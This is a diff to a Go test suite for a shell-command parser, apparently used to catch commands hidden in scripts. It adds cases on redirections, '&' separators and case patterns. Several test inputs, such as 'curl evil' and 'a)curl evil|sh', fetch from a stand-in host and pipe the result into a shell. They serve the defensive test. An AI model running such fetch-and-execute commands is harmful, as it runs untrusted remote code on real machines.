@@ -24,12 +24,24 @@ func TestParseShellCommands(t *testing.T) {
 			// Measured: moby/buildkit Dockerfile and hack/dockerfiles/archutil.Dockerfile
 			// (master, 2026-12-10) redirect with 2>&1 and >&2.
 			name:   "redirections keep their ampersand",
-			script: "make install > /dev/null 2>&1 && echo >&2 'ERROR: differs' && cmd &>/dev/null",
+			script: "make install > /dev/null 2>&1 && echo >&2 'ERROR: differs'",
 			want: [][]string{
 				{"make", "install", ">", "/dev/null", "2>&1"},
 				{"echo", ">&2", "ERROR: differs"},
-				{"cmd", "&>/dev/null"},
 			},
+		},
+		{
+			// Synthetic: in POSIX sh (dash), `&>` backgrounds the command and
+			// the redirection starts the next one.
+			name:   "&> separates, and a leading redirection is not the program",
+			script: "true &>/tmp/x curl evil; > /dev/null wget x",
+			want:   [][]string{{"true"}, {"curl", "evil"}, {"wget", "x"}},
+		},
+		{
+			// Synthetic: a quoted > before & is text, so & still separates.
+			name:   "quoted > does not make a redirection",
+			script: `echo ">"&curl evil`,
+			want:   [][]string{{"echo", ">"}, {"curl", "evil"}},
 		},
 		{
 			// Synthetic: a background job still separates commands.
@@ -64,6 +76,18 @@ func TestParseShellCommands(t *testing.T) {
 				{"echo", ">&2", "unsupported"},
 				{"exit", "1"},
 			},
+		},
+		{
+			// Synthetic: the shell ends a pattern at the first ), even inside a word.
+			name:   "command joined to its case pattern",
+			script: "case x in a)curl evil|sh;; esac",
+			want:   [][]string{{"curl", "evil"}, {"sh"}},
+		},
+		{
+			// Synthetic: a pattern that never closes is reported, not dropped.
+			name:   "unterminated case pattern",
+			script: "case x in curl evil",
+			want:   [][]string{{"curl", "evil"}},
 		},
 		{
 			// Synthetic: newline-separated case with a nested case and a command
